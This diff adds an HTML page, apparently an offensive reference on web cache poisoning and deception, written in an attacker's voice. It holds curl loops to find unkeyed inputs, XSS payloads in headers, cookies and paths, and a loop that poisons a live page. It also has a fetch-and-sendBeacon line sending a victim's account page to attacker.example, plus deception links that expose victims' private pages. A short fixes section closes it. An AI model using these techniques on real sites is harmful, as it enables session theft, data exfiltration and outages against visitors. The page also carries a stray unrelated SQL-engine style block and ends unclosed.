@@ -1,0 +1,358 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Web cache poisoning and deception — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Web<span>Cache</span></div>
+  <span class="tag">Web cache reference · poisoning and deception</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Web cache poisoning and deception — Reference</h1>
+    <div class="sub">A cache keeps the answer it gave one visitor and gives it to the rest. Either I get something of mine into that answer, or I get somebody&#x27;s private answer kept where I can ask for it</div>
+  </div>
+  <div id="content">
+<p>A practical reference for testing sites that sit behind a cache: a reverse proxy, a CDN, or a cache inside the application. Use only on systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Is there a cache? The same address twice: Age, X-Cache, or a second answer identical to the first, down to the time printed on it.</span><span class="ln">2. Work on an address of my own: ?cb=&lt;a number&gt;. First check that the query is part of the key, or the number protects nobody.</span><span class="ln">3. What is in the key? Keep a copy, change one thing, ask again. HIT: that thing does not count.</span><span class="ln">4. What changes the answer and does not count? Headers, cookies, parameters, the path as written. That is the way in.</span><span class="ln">5. Where does it land? The address of a script, an attribute, a script block, a Location, the status.</span><span class="ln">6. A private page, and somebody who opens links? Deception needs nothing reflected at all.</span><span class="ln">7. Attack first, check second, repeat. The first request after a copy expires becomes the copy, a check included.</span><span class="ln">8. Then the real address, without the number, timed to the visit.</span></code></pre>
+<h1 id="detect">Is there a cache?</h1>
+<pre><code><span class="ln">curl -s -o /dev/null -D- 'https://target.example/?cb=1' | grep -iE '^(age|via|vary|x-cache|x-varnish|cf-cache|cache-)'</span><span class="ln">curl -s -o /dev/null -D- 'https://target.example/?cb=1' | grep -iE '^(age|via|vary|x-cache|x-varnish|cf-cache|cache-)'</span><span class="ln"><span class="c-cmt"># no header says anything: the same number gives the same page, another number gives another</span></span><span class="ln">for n in 1 1 2; do curl -s "https://target.example/?cb=$n" | md5sum; done</span></code></pre>
+<table>
+<thead><tr><th>Header</th><th>A copy</th><th>Printed for me</th></tr></thead>
+<tbody>
+<tr><td><code>Age</code></td><td>Greater than 0</td><td>0, or missing</td></tr>
+<tr><td><code>X-Cache</code>, <code>X-Cache-Status</code></td><td><code>HIT</code>, <code>STALE</code>, <code>UPDATING</code></td><td><code>MISS</code>, <code>EXPIRED</code>, <code>BYPASS</code></td></tr>
+<tr><td><code>CF-Cache-Status</code></td><td><code>HIT</code></td><td><code>MISS</code>, <code>EXPIRED</code>. <code>DYNAMIC</code>: that address is not cached at all</td></tr>
+<tr><td><code>X-Varnish</code></td><td>Two numbers</td><td>One number</td></tr>
+<tr><td><code>Cache-Status</code></td><td><code>…; hit</code></td><td><code>…; fwd=miss</code></td></tr>
+<tr><td><code>Cache-Control: public, max-age=30</code></td><td>Kept for 30 seconds</td><td></td></tr>
+<tr><td><code>Cache-Control: private</code>, <code>no-store</code></td><td>Should not be kept. Check: some rules ignore it</td><td></td></tr>
+</tbody>
+</table>
+<p>nginx says nothing unless its administrator added a header. There the only sign is a page that comes back identical: the same time, the same token, the same counter.</p>
+<p>Look everywhere, not only at the front page: its scripts and styles, a page that does not exist, <code>/robots.txt</code>. Always <code>MISS</code>? Ask without cookies, and ask for a <code>.js</code>.</p>
+<h1 id="key">What is in the key</h1>
+<p>The key is what the cache compares to decide that two requests are the same: usually the host, the path and the query. Anything that changes the answer and is not in the key is a way in.</p>
+<pre><code><span class="ln">k=$RANDOM</span><span class="ln">curl -s -o /dev/null "https://target.example/?cb=$k"                         # keep a copy</span><span class="ln">curl -s -o /dev/null -D- "https://target.example/?cb=$k&amp;zqx=1"      | grep -i x-cache    # another parameter</span><span class="ln">curl -s -o /dev/null -D- "https://target.example/?cb=$k" -H 'Cookie: zqx=1'   | grep -i x-cache</span><span class="ln">curl -s -o /dev/null -D- "https://target.example/?cb=$k" -A zqx                 | grep -i x-cache</span><span class="ln">curl -s -o /dev/null -D- "https://target.example/?cb=$k" -H 'X-Forwarded-Host: zqx.example' | grep -i x-cache</span><span class="ln">curl -s -o /dev/null -D- --path-as-is "https://target.example//?cb=$k"          | grep -i x-cache</span></code></pre>
+<table>
+<thead><tr><th>Usually in the key</th><th>Usually not</th></tr></thead>
+<tbody>
+<tr><td>Host, path, the whole query and its order</td><td><code>X-Forwarded-*</code>, <code>User-Agent</code>, <code>Origin</code>, cookies</td></tr>
+<tr><td>Whatever the answer names in <code>Vary</code></td><td><code>Authorization</code>, the body of a <code>GET</code></td></tr>
+</tbody>
+</table>
+<p>How caches differ, as they come:</p>
+<ul>
+<li><strong>nginx</strong> keeps nothing without a rule. With one, cookies neither stop a copy nor count. It cannot be told to refresh: wait for the copy to expire.</li>
+<li><strong>Varnish</strong> does not use the cache at all for a request with a cookie or <code>Authorization</code>, unless its VCL removes them.</li>
+<li><strong>Apache, Squid, HAProxy</strong> obey a <code>Cache-Control: no-cache</code> in my request and replace the copy at once.</li>
+<li><strong>CDNs</strong> mostly keep by file extension and leave HTML alone.</li>
+</ul>
+<p>When the query is not in the key, <code>?cb=</code> protects nobody. Put the number somewhere that does count: a path segment the application ignores, or a header named in <code>Vary</code>.</p>
+<h1 id="stored">A private answer that is already kept</h1>
+<p>Before attacking anything, ask for what is private with no session at all, more than once.</p>
+<pre><code><span class="ln">for p in /account /profile /api/me /admin /dashboard /proofs /staff; do curl -s -o /dev/null -w "%{http_code} $p\n" "https://target.example$p"; done</span></code></pre>
+<p>A <code>302</code> now and a <code>200</code> a few seconds later is a cache handing out the copy made for whoever asked last. It happens when the key has no session in it and the cache was told to ignore what the application says: <code>proxy_ignore_headers Cache-Control</code>, <code>CacheStorePrivate On</code>, a VCL that removes cookies. A kept <code>Set-Cookie</code> is the same mistake, and gives the next visitor somebody's session.</p>
+<h1 id="headers">Poisoning: a header</h1>
+<pre><code><span class="ln">for h in X-Forwarded-Host X-Host X-Forwarded-Server X-Original-Host X-Forwarded-For X-Real-IP X-Forwarded-Port X-Forwarded-Prefix X-Forwarded-Proto X-Original-URL X-Rewrite-URL Referer Origin Accept-Language; do</span><span class="ln">  k=$RANDOM; curl -s -o /dev/null "https://target.example/?cb=$k" -H "$h: zqx.example"</span><span class="ln">  curl -s "https://target.example/?cb=$k" | grep -q zqx &amp;&amp; echo "$h is kept"</span><span class="ln">done</span></code></pre>
+<p>The first request sends the header, the second does not. If <code>zqx</code> is in the second answer, the header changes the page and the cache hands the change to everybody.</p>
+<table>
+<thead><tr><th>It lands in</th><th>Do</th></tr></thead>
+<tbody>
+<tr><td><code>&lt;script src="//zqx.example/app.js"&gt;</code></td><td>Serve that file myself, same path, <code>Content-Type: text/javascript</code></td></tr>
+<tr><td>An attribute: <code>canonical</code>, <code>og:url</code>, <code>href</code>, <code>action</code></td><td><code>X-Forwarded-Host: x"&gt;&lt;script src=//attacker.example/x.js&gt;&lt;/script&gt;</code></td></tr>
+<tr><td>A string in a script</td><td><code>x"-alert(1)-"</code>, or <code>&lt;/script&gt;&lt;script&gt;…</code> when quotes are escaped</td></tr>
+<tr><td>The address of a JSON the page fetches</td><td>Serve the JSON, with <code>Access-Control-Allow-Origin: *</code></td></tr>
+<tr><td><code>Location:</code></td><td>A kept redirect, below</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln"><span class="c-cmt"># attack, then check, then wait. Never the check first</span></span><span class="ln">until curl -s -o /dev/null https://target.example/ -H 'X-Forwarded-Host: attacker.example'; curl -s https://target.example/ | grep -q attacker.example; do sleep 2; done</span></code></pre>
+<p>My script runs on the target's origin, in the browser of whoever is handed the copy. It reads what that visitor can read, <code>HttpOnly</code> cookie or not:</p>
+<pre><code><span class="ln">fetch('/account').then(r =&gt; r.text()).then(t =&gt; navigator.sendBeacon('https://attacker.example/c', t))</span></code></pre>
+<h1 id="cookies">Poisoning: a cookie</h1>
+<p>Cookies the site sets itself (<code>lang</code>, <code>theme</code>, <code>currency</code>, <code>edition</code>) are often written into the page, and are almost never in the key.</p>
+<pre><code><span class="ln">Cookie: lang=&lt;/script&gt;&lt;script&gt;alert(1)&lt;/script&gt;       inside a script block: works even when quotes are escaped</span><span class="ln">Cookie: lang=x&lt;svg/onload=alert(1)&gt;                   in the text of the page</span><span class="ln">Cookie: lang=x"-alert(1)-"                            in a script string</span><span class="ln">Cookie: lang=x%22-alert(1)-%22                        the same, where the application decodes %XX (PHP, Express)</span></code></pre>
+<p>A <code>;</code> ends a cookie and a space is not allowed: send them as <code>%3B</code> and <code>%20</code> where the application decodes, or write the code without them (backticks, commas).</p>
+<h1 id="params">Poisoning: a parameter the cache leaves out</h1>
+<p>Tracking parameters are removed from the key so that every newsletter link does not make a copy of its own. If the page prints the address it was asked for, they are a way in.</p>
+<pre><code><span class="ln">for p in utm_source utm_medium utm_campaign utm_content utm_term gclid fbclid ref lang callback _; do</span><span class="ln">  k=$RANDOM; curl -s -o /dev/null "https://target.example/?cb=$k&amp;$p=zqx$k"</span><span class="ln">  curl -s "https://target.example/?cb=$k" | grep -q "zqx$k" &amp;&amp; echo "$p is not in the key"</span><span class="ln">done</span><span class="ln"><span class="c-cmt"># a browser would encode the quote. curl does not, and the copy is kept as it was printed</span></span><span class="ln">curl -s -o /dev/null 'https://target.example/?utm_content="&gt;&lt;script&gt;alert(1)&lt;/script&gt;'</span></code></pre>
+<p>Same copy for <code>?cb=1</code> and <code>?cb=2</code>: no parameter counts at all, and any of them will do.</p>
+<h1 id="cloaking">Cloaking a parameter</h1>
+<p>The cache looks at one parameter (<code>callback</code>, <code>id</code>) and that is the one to change. Hide the second value where the cache does not look and the application does.</p>
+<pre><code><span class="ln">/js/geo.js?callback=show&amp;callback=alert(1)//             sent twice</span><span class="ln">/js/geo.js?callback=show&amp;utm_content=x;callback=alert(1)//      behind a ; (the utm parameter is not in the key)</span><span class="ln">GET /js/geo.js?callback=show   with a body:  callback=alert(1)//      a "fat GET"</span><span class="ln">GET /js/geo.js?callback=show   with X-HTTP-Method-Override: POST and that body</span></code></pre>
+<table>
+<thead><tr><th>Sent twice, the application uses</th><th></th></tr></thead>
+<tbody>
+<tr><td>The last</td><td>PHP, Django, Rails, Tornado</td></tr>
+<tr><td>The first</td><td>Flask, Go, Node's <code>URLSearchParams</code></td></tr>
+</tbody>
+</table>
+<p>nginx's <code>$arg_name</code> is the first. With <code>$arg_callback</code> in the key and PHP behind it, the copy kept for the first value is written with the second. A <code>;</code> only separates parameters in old stacks (Python before 3.9.2, Go before 1.17, Rack 2). A body on a <code>GET</code> is passed on by most caches and read by the frameworks that merge every source of parameters into one.</p>
+<p>For JSONP the code has to end in something callable: <code>alert(1);show</code> keeps the page working.</p>
+<h1 id="path">The path: as written, and tidied up</h1>
+<pre><code><span class="ln">curl -s --path-as-is 'https://target.example/zqx&lt;b&gt;1' | grep -c 'zqx&lt;b&gt;1'</span></code></pre>
+<p>A missing page that prints its address as written is no XSS in a browser, which sends <code>%3C</code>. With a cache that keys on the tidy path it is: the copy printed for my raw request is handed to the browser that asks with <code>%3C</code>.</p>
+<pre><code><span class="ln">curl -s -o /dev/null --path-as-is 'https://target.example/zqx&lt;script&gt;alert(1)&lt;/script&gt;'</span><span class="ln">curl -s 'https://target.example/zqx%3Cscript%3Ealert(1)%3C/script%3E' | grep -c '&lt;script&gt;alert(1)'</span></code></pre>
+<p>Tidying also resolves <code>/../</code>, so a raw address can carry a payload and still be the key of a page people really open:</p>
+<pre><code><span class="ln">/&lt;script/src=//attacker.example/x.js&gt;&lt;/script&gt;/../../../../../archive/1998       -&gt;  key: /archive/1998</span></code></pre>
+<p>Every slash in the payload opens a folder that has to be closed with one more <code>/..</code>. A doubled slash counts once. No spaces, no <code>?</code>.</p>
+<table>
+<thead><tr><th>nginx <code>proxy_cache_key</code></th><th>Tidy path</th><th>Query</th></tr></thead>
+<tbody>
+<tr><td>default, or with <code>$request_uri</code></td><td>No: the address as written</td><td>In the key</td></tr>
+<tr><td><code>$uri$is_args$args</code></td><td>Yes</td><td>In the key, as written</td></tr>
+<tr><td><code>$uri</code> alone</td><td>Yes</td><td>Not in the key at all</td></tr>
+<tr><td><code>$uri$arg_id</code></td><td>Yes</td><td>Only the first <code>id</code></td></tr>
+</tbody>
+</table>
+<h1 id="redirects">A redirect that is kept</h1>
+<pre><code><span class="ln">curl -s -o /dev/null -D- 'https://target.example/?cb=1' -H 'X-Forwarded-Proto: http' | grep -i '^location'</span><span class="ln">curl -s -o /dev/null -D- 'https://target.example/?cb=2' -H 'X-Forwarded-Scheme: http' -H 'X-Forwarded-Host: zqx.example' | grep -i '^location'</span></code></pre>
+<p>One header makes the application redirect, a second one says where to. Poison the script, not the page: the page stays as it was, and its <code>&lt;script src&gt;</code> follows the redirect to my server. If the redirect goes to <code>https://</code> on my host I need a certificate there. If it only swaps the scheme, the page redirects to itself: that is an outage, not a theft.</p>
+<h1 id="errors">An error that is kept</h1>
+<p>The cache lets something through that the application refuses, and keeps the refusal. For a report, show it on an address with <code>?cb=</code> only: on the real one it is an outage.</p>
+<pre><code><span class="ln">-H 'X-HTTP-Method-Override: DELETE'                  another method: 404 or 405</span><span class="ln">-H "X-A: $(printf 'A%.0s' $(seq 9000))"              a header longer than the server behind accepts: 400 or 431</span><span class="ln">-H "$(printf 'X-A: a\001b')"                         a byte that is not allowed: 400</span><span class="ln">-H 'X-Forwarded-Proto: http'                         a redirect to itself</span><span class="ln">-H 'Range: bytes=zqx'   -H 'Authorization: Basic enF4'</span></code></pre>
+<p>It works where the cache is more tolerant than what is behind it, and where errors are kept: <code>proxy_cache_valid any</code>, or an error page sent with <code>Cache-Control: public</code>.</p>
+<h1 id="vary">Vary: one copy per kind of visitor</h1>
+<table>
+<thead><tr><th>The answer says</th><th>The copy I poison reaches</th></tr></thead>
+<tbody>
+<tr><td><code>Vary: User-Agent</code></td><td>Browsers that send exactly the <code>User-Agent</code> I sent</td></tr>
+<tr><td><code>Vary: Accept-Encoding</code></td><td>The same <code>Accept-Encoding</code>. Browsers send <code>gzip, deflate</code> over http and <code>gzip, deflate, br, zstd</code> over https. curl sends none</td></tr>
+<tr><td><code>Vary: Cookie</code></td><td>Visitors with the same cookies: in practice, visitors with none</td></tr>
+<tr><td><code>Vary: Origin</code></td><td>Requests made by script from that origin</td></tr>
+</tbody>
+</table>
+<p>To learn somebody's <code>User-Agent</code>, have their browser load something of mine: a picture in a comment, a profile, a letter. Then:</p>
+<pre><code><span class="ln">curl -s -o /dev/null https://target.example/ -A "$THEIRS" -H 'X-Forwarded-Host: attacker.example'</span></code></pre>
+<p>A poison that I can see with curl and the victim never gets is usually this.</p>
+<h1 id="deception">Deception: somebody's private page, kept</h1>
+<p>Nothing is reflected. A private page (<code>/account</code>, <code>/profile</code>, <code>/api/me</code>) is asked for under an address the cache takes for a file. Test it with my own account first:</p>
+<pre><code><span class="ln">curl -s -b "$MINE" 'https://target.example/account/zqx1.css' | grep -c "$MY_NAME"      # 1: the application still serves the page</span><span class="ln">curl -s            'https://target.example/account/zqx1.css' | grep -c "$MY_NAME"      # 1: and anybody can read the copy</span></code></pre>
+<p>Then the victim opens an address with a name nobody has used, and I read it right after:</p>
+<pre><code><span class="ln">&lt;script&gt;location = 'https://target.example/account/zqx9001.css'&lt;/script&gt;</span></code></pre>
+<ul>
+<li>I never open that address first: the copy would be mine.</li>
+<li>They have to navigate there. An <code>&lt;img&gt;</code> from another site does not carry a <code>Lax</code> cookie.</li>
+<li><code>Vary: Cookie</code> on the page: the copy only answers to their cookie. Look for another page.</li>
+<li>What to read: an API key, a CSRF token, an email address, an id for the next step.</li>
+</ul>
+<h1 id="traversal">Which address, for which rule</h1>
+<table>
+<thead><tr><th>The cache keeps what</th><th>Address</th></tr></thead>
+<tbody>
+<tr><td>Ends like a file, looking at the whole URL</td><td><code>/account?x.css</code></td></tr>
+<tr><td>Ends like a file, looking at the path</td><td><code>/account/x.css</code> · <code>/account;x.css</code> (Java) · <code>/account.css</code> (Rails)</td></tr>
+<tr><td>Is under <code>/static/</code>, after tidying the path</td><td><code>/account/..%2fstatic/x</code>, where the application serves the page under any longer path</td></tr>
+<tr><td>Is under <code>/static/</code>, on the path as written</td><td><code>/static/..%2faccount</code>, where something behind decodes the slash</td></tr>
+<tr><td>Is one of a few files (<code>/robots.txt</code>)</td><td><code>/account;%2f..%2frobots.txt</code> (Java)</td></tr>
+</tbody>
+</table>
+<p><code>%2f</code> is a slash for a server that decodes before it decides and three characters for one that does not. That difference is the whole attack: one side sees a private page, the other a file. A rule that says "never keep anything under <code>/admin/</code>" is decided the same way, and is left the same way.</p>
+<p>A browser resolves <code>../</code> before sending, so those never arrive. It leaves <code>..%2f</code>, <code>..;/</code>, <code>%0a</code> and <code>//</code> alone. With curl everything goes, with <code>--path-as-is</code>.</p>
+<pre><code><span class="ln"><span class="c-cmt"># which character cuts the path short, for this application?</span></span><span class="ln">for d in ';' '!' ',' ':' '%00' '%0a' '%23' '%2f' '%3b' '%3f'; do printf '%-5s ' "$d"; curl -s -b "$MINE" "https://target.example/account${d}x" | grep -c "$MY_NAME"; done</span></code></pre>
+<h1 id="token">When the session is not a cookie</h1>
+<p>An API that wants a token in a header cannot be reached by a link: the browser does not add the header. The application's own script does. If it builds an address from something in the page's address, I choose which address it asks for, with the victim's token:</p>
+<pre><code><span class="ln">the page does      fetch('/api/issues/' + issue, { headers: { 'X-Auth-Token': token } })     issue comes from ?issue=</span><span class="ln">I send             https://target.example/read?issue=../me/zqx9003.css</span><span class="ln">their browser asks /api/me/zqx9003.css      with their token</span><span class="ln">I read             curl -s https://target.example/api/me/zqx9003.css</span></code></pre>
+<p>Two relatives of the same idea:</p>
+<ul>
+<li><strong>An XSS that only I can see</strong> (my own profile). Keep my page with a deception address and</li>
+</ul>
+<p>send that address: it now runs in their browser, on the site, with their session.</p>
+<ul>
+<li><strong>HTML but no script</strong> in a place they will look at: <code>&lt;img src="/account/zqx9002.css"&gt;</code>.</li>
+</ul>
+<p>A request from the site itself always carries the cookie, and the copy is there for me.</p>
+<h1 id="internal">A cache inside the application</h1>
+<p>No header at all, and the second answer is the first. Decorators and middleware (<code>@cache.cached()</code>, <code>cache_page()</code>, <code>apicache</code>) often key on the path alone: not the query, not the cookie, sometimes not even the method.</p>
+<pre><code><span class="ln">for n in 1 1 2; do curl -s "https://target.example/search?q=$n" | md5sum; done       # three equal: the query does not count</span><span class="ln">curl -s -b "$MINE" https://target.example/account &gt;/dev/null; curl -s https://target.example/account | grep -c "$MY_NAME"</span></code></pre>
+<h1 id="config">With the configuration in hand</h1>
+<pre><code><span class="ln">grep -rnE 'proxy_cache|proxy_ignore|vcl_hash|hash_data|req\.url ?~|beresp\.ttl|CacheEnable|CacheIgnore|CacheStore|@cache|cache_page|apicache' .</span></code></pre>
+<table>
+<thead><tr><th>It says</th><th>It allows</th></tr></thead>
+<tbody>
+<tr><td>nginx <code>proxy_cache</code> and no <code>proxy_cache_key</code></td><td>The default key has no <code>Host</code> in it: the header is one more way in</td></tr>
+<tr><td><code>proxy_cache_key</code> with <code>$uri</code></td><td>Raw and tidy paths share a copy</td></tr>
+<tr><td><code>proxy_cache_key</code> with no <code>$args</code> or <code>$request_uri</code></td><td>No parameter counts</td></tr>
+<tr><td><code>proxy_cache_key</code> with <code>$arg_id</code></td><td><code>?id=1&amp;id=2</code></td></tr>
+<tr><td><code>proxy_ignore_headers Cache-Control Set-Cookie</code></td><td>Private pages and pages that set cookies are kept</td></tr>
+<tr><td><code>proxy_ignore_headers Vary</code></td><td>One copy for everybody, whatever the page says</td></tr>
+<tr><td><code>proxy_cache_valid any …</code>, or <code>404</code>, <code>301</code></td><td>Errors and redirects are kept</td></tr>
+<tr><td><code>location ~* \.css$</code> with a cache</td><td>Deception by ending, on the path</td></tr>
+<tr><td><code>location /static/</code> with a cache</td><td>Deception by folder, through <code>..%2f</code></td></tr>
+<tr><td>VCL <code>if (req.url ~ "\.css$")</code></td><td>Deception by ending, on the whole URL: <code>?x.css</code></td></tr>
+<tr><td>VCL <code>unset req.http.Cookie</code></td><td>Answers to signed-in visitors are kept too</td></tr>
+<tr><td>Apache <code>CacheStorePrivate On</code>, <code>CacheStoreNoStore On</code>, <code>CacheIgnoreQueryString On</code></td><td>Private answers are kept; no parameter counts</td></tr>
+</tbody>
+</table>
+<h1 id="fixes">Fixes</h1>
+<pre><code><span class="ln"><span class="c-cmt"># the key holds everything that changes the answer, or the cache removes it before the application sees it</span></span><span class="ln">proxy_set_header X-Forwarded-Host "";</span><span class="ln">proxy_cache_key "$scheme$host$request_uri";</span><span class="ln"><span class="c-cmt"># the application decides what is private, and the cache obeys</span></span><span class="ln">add_header Cache-Control "private, no-store";            # on every page about one visitor</span><span class="ln"><span class="c-cmt"># no proxy_ignore_headers Cache-Control, no proxy_cache_valid any</span></span></code></pre>
+<ul>
+<li>Do not build pages, links or redirects from <code>X-Forwarded-*</code> unless the proxy in front sets</li>
+</ul>
+<p>them and removes the visitor's own.</p>
+<ul>
+<li>Keep by folder, never by ending, and decide on the same form of the path the application</li>
+</ul>
+<p>will see. An address the application does not know is a 404: <code>/account/x.css</code> is not <code>/account</code>.</p>
+<ul>
+<li>Do not keep errors, redirects or anything with <code>Set-Cookie</code>.</li>
+<li>The same limits for headers, methods and characters in the cache and behind it.</li>
+<li>Escape what is printed, the address of the page included. The cache only spreads the bug.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
